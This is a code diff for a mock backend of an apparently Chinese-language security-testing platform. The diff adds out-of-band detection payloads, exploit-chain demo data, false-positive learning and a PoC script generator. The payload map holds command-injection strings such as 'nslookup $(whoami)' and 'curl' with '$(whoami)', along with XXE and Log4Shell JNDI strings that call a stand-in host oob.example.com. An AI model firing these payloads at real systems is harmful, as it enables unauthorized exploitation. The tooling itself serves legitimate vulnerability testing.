@@ -1065,6 +1065,7 @@ interface MockOob {
   note?: string;
   interactions: Record<string, unknown>[];
   http_url: string;
+  dns_domain?: string;
   payloads: Record<string, string>;
 }
 const mockOob: MockOob[] = [];
@@ -1077,12 +1078,18 @@ function mockOobView(tok: string, note: string): MockOob {
     note,
     interactions: [],
     http_url: base,
+    dns_domain: tok + ".oob.example.com",
     payloads: {
       http_ssrf: base,
       curl: "curl " + base + "/$(whoami)",
       wget_dns: "wget http://" + host + "/api/public/oob/" + tok + "/`hostname`",
       xxe: '<!ENTITY % x SYSTEM "' + base + '/xxe"> %x;',
       log4shell_url: "${jndi:ldap://" + host + "/" + tok + "}",
+      dns_domain: tok + ".oob.example.com",
+      dns_curl: "curl http://" + tok + ".oob.example.com/",
+      dns_nslookup: "nslookup $(whoami)." + tok + ".oob.example.com",
+      log4shell_dns: "${jndi:dns://" + tok + ".oob.example.com}",
+      xxe_dns: '<!ENTITY % x SYSTEM "http://' + tok + '.oob.example.com/x"> %x;',
     },
   };
 }
@@ -1156,6 +1163,22 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       seed: "由任务 #" + parent + " 分叉" + (note ? "：" + note : "") + "。换一条路径重新推进。",
     };
   }
+  // #11 编排派生（控制面）
+  if (seg[0] === "tasks" && seg[2] === "orchestrate" && m === "POST") {
+    const assignments = Array.isArray(b.assignments) ? (b.assignments as Record<string, unknown>[]) : [];
+    return {
+      parent_id: seg[1],
+      strategy: typeof b.strategy === "string" ? b.strategy : "parallel",
+      count: assignments.length,
+      spawned: assignments.map((a, i) => ({
+        id: "t-orch-" + Math.random().toString(16).slice(2, 8),
+        name: "编排·第 " + (i + 1) + " 路",
+        role: String(a.role ?? a.role_key ?? `第 ${i + 1} 路`),
+        role_key: String(a.role_key ?? ""),
+        angle: String(a.angle ?? "按角色职责自主推进"),
+      })),
+    };
+  }
   // #11 多 Agent 协作
   if (seg[0] === "tasks" && seg[2] === "orchestration" && m === "GET") {
     return {
@@ -1227,6 +1250,16 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     };
   }
   // #6 OOB 带外监测
+  if (path === "/oob/dns-config") {
+    if (m === "PUT")
+      return {
+        enabled: !!b.enabled,
+        zone: String(b.zone ?? ""),
+        listen: String(b.listen ?? ""),
+        answer_ip: String(b.answer_ip ?? ""),
+      };
+    return { enabled: false, zone: "oob.example.com", listen: "", answer_ip: "" };
+  }
   if (path === "/oob/register" && m === "POST") {
     const tok = Math.random().toString(16).slice(2, 10);
     const t = mockOobView(tok, typeof b.note === "string" ? b.note : "");
@@ -1275,6 +1308,86 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
 
   // 攻击路径 / kill-chain（demo 静态示例）
+  if (seg[0] === "tasks" && seg[2] === "exploit-chains" && m === "GET") {
+    return {
+      finding_count: 2,
+      single_count: 2,
+      combo_count: 1,
+      chains: [
+        {
+          kind: "combo",
+          title: "认证缺陷 + 越权 → 管理员接管",
+          finding_ids: ["f-1", "f-9"],
+          base_severity: "high",
+          projected_impact: "critical",
+          confidence: "high",
+          knowledge_hint: "认证绕过 越权 垂直提权 管理员",
+          summary: "认证缺陷取得任意低权会话，叠加越权写入把普通账户提权为管理员。",
+          steps: [
+            {
+              order: 1,
+              stage: "立足点",
+              action: "取得任意有效会话",
+              technique: "认证缺陷登录为普通用户",
+              precondition: "存在认证缺陷",
+              outcome: "获得低权会话",
+              risk: "medium",
+            },
+            {
+              order: 2,
+              stage: "升级",
+              action: "越权改角色/接管",
+              technique: "借越权写接口改角色或他人凭据",
+              precondition: "存在越权写",
+              outcome: "提权为管理员/接管账户",
+              risk: "high",
+            },
+          ],
+        },
+        {
+          kind: "single",
+          title: "越权访问 → 批量数据 → 账户接管",
+          finding_ids: ["f-1"],
+          base_class: "BOLA",
+          base_severity: "high",
+          projected_impact: "high",
+          confidence: "medium",
+          knowledge_hint: "IDOR 越权 水平垂直 账户接管",
+          summary: "基于该漏洞类别的标准升级路径，逐级评估可达的最终影响。",
+          steps: [
+            {
+              order: 1,
+              stage: "立足点",
+              action: "确认对象可越权访问",
+              technique: "遍历/篡改 id、UUID、引用，比对返回",
+              precondition: "存在直接对象引用",
+              outcome: "确认越权范围",
+              risk: "low",
+            },
+            {
+              order: 2,
+              stage: "升级",
+              action: "批量拉取他人数据",
+              technique: "脚本化遍历，评估数据敏感度与量级",
+              precondition: "越权读取有效",
+              outcome: "批量泄露用户数据",
+              risk: "medium",
+            },
+            {
+              order: 3,
+              stage: "升级",
+              action: "越权写操作与接管",
+              technique: "改他人邮箱/密码/角色，组合提权到管理员",
+              precondition: "存在越权写入点",
+              outcome: "账户接管/垂直提权",
+              risk: "high",
+            },
+          ],
+        },
+      ],
+    };
+  }
+
   if (seg[0] === "tasks" && seg[2] === "attack-paths" && m === "GET") {
     return {
       paths: [
@@ -2444,6 +2557,106 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       queued: false,
     };
   }
+  // 修复建议（RAG）:GET /exploration/findings/<id>/advice —— 用漏洞标题/类别去知识库检索。
+  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "advice" && m === "GET") {
+    const f = mockFindings.find((x) => x.id === seg[2]);
+    const query = f ? `${f.name ?? ""} ${f.vulnclass ?? ""}`.trim() : "";
+    const needle = query.toLowerCase();
+    const topK = Number(q.get("top_k")) || 4;
+    const scored = MOCK_KNOWLEDGE_DOCS.map((doc) => {
+      const hay = `${doc.title} ${doc.category} ${doc.content}`.toLowerCase();
+      let score = 0;
+      for (const tok of needle.split(/\s+/).filter(Boolean)) if (hay.includes(tok)) score += 1;
+      return { doc, score };
+    })
+      .sort((a, z) => z.score - a.score)
+      .slice(0, topK)
+      .map((row, index) => ({
+        doc_id: row.doc.id,
+        title: row.doc.title,
+        category: row.doc.category,
+        scope: row.doc.scope,
+        content: row.doc.content ?? "",
+        score: Math.max(0.41, 0.88 - index * 0.12),
+      }));
+    return { mode: "semantic", query, hits: scored };
+  }
+
+  // 误报学习:GET /exploration/findings/<id>/fp-suggestion —— demo 对 xss 类别给命中示例。
+  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "fp-suggestion" && m === "GET") {
+    const f = mockFindings.find((x) => x.id === seg[2]);
+    const cls = (f?.vulnclass ?? "").toLowerCase();
+    if (cls.includes("xss") || cls.includes("反射")) {
+      return {
+        match: true,
+        signature: `${cls}|*`,
+        hits: 3,
+        confidence: "high",
+        sample_name: "搜索框反射型 XSS",
+        reason: "经复核为前端已做输出编码，无法注入",
+        note: "历史上相同类别且相同名称的漏洞被判为误报",
+      };
+    }
+    return { match: false };
+  }
+  // 误报学习签名列表:GET/DELETE /findings/fp-signatures
+  if (seg[0] === "findings" && seg[1] === "fp-signatures") {
+    if (m === "DELETE") return { ok: true };
+    return {
+      items: [
+        {
+          signature: "xss|搜索框反射型 xss",
+          vulnclass: "xss",
+          name_norm: "搜索框反射型 xss",
+          sample_name: "搜索框反射型 XSS",
+          hits: 3,
+          reason: "经复核为前端已做输出编码，无法注入",
+          first_at: new Date(Date.now() - 864e5 * 6).toISOString(),
+          last_at: new Date(Date.now() - 864e5).toISOString(),
+        },
+      ],
+    };
+  }
+
+  // PoC/复现脚本生成器:GET /exploration/findings/<id>/poc?format=&mode= —— demo 确定性渲染。
+  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "poc" && m === "GET") {
+    const f = mockFindings.find((x) => x.id === seg[2]);
+    const format = ["python", "http"].includes(q.get("format") || "") ? (q.get("format") as string) : "curl";
+    const mode = q.get("mode") === "destructive" ? "destructive" : "verify";
+    const bindings = mockTrafficBindings(seg[2]);
+    const snap = bindings.find((x) => x.role === "proof")?.snapshot ?? bindings[0]?.snapshot;
+    const derived = !snap;
+    const url = snap?.url ?? "https://TARGET/PATH";
+    const method = (snap?.method ?? "GET").toUpperCase();
+    const label = f?.name || f?.vulnclass || "(未命名)";
+    const banner =
+      mode === "destructive"
+        ? "⚠ 破坏性模式: 此脚本可能对目标造成实际更改, 仅在明确授权范围内运行."
+        : "验证模式: 按抓包原样复现, 仅用于确认漏洞是否存在.";
+    const head = [`# ${(f?.vulnclass || "FINDING").toUpperCase()} PoC — ${label}`];
+    if (f?.severity) head.push(`# 严重度: ${f.severity}`);
+    head.push(`# ${banner}`);
+    if (derived) head.push("# 注意: 本漏洞无抓包证据, 下方请求为推断骨架, 需人工补全参数/payload.");
+    head.push("#");
+    let source = "";
+    if (format === "python") {
+      source = `${head.join("\n")}\nimport requests\n\nurl = ${JSON.stringify(url)}\nheaders = {}\n\nr = requests.request(${JSON.stringify(method)}, url, headers=headers, timeout=15, verify=False)\nprint(r.status_code)\nprint(r.text[:2000])\n`;
+    } else if (format === "http") {
+      let host = "TARGET";
+      let pathq = "/";
+      try {
+        const u = new URL(url);
+        host = u.host;
+        pathq = u.pathname + u.search || "/";
+      } catch {}
+      source = `${head.join("\n")}\n${method} ${pathq} HTTP/1.1\nHost: ${host}\n\n`;
+    } else {
+      source = `${head.join("\n")}\ncurl -i -sk \\\n  -X ${method} '${url}'\n`;
+    }
+    const language = format === "curl" ? "bash" : format;
+    return { format, mode, language, derived, source };
+  }
+
   // 关联流量证据:列表 / 绑定 / 编辑 / 解绑 / 排序 / 单条报文详情(demo 内存态)。
   // seg = ["exploration","findings",<id>,"traffic", ...]
   if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "traffic") {
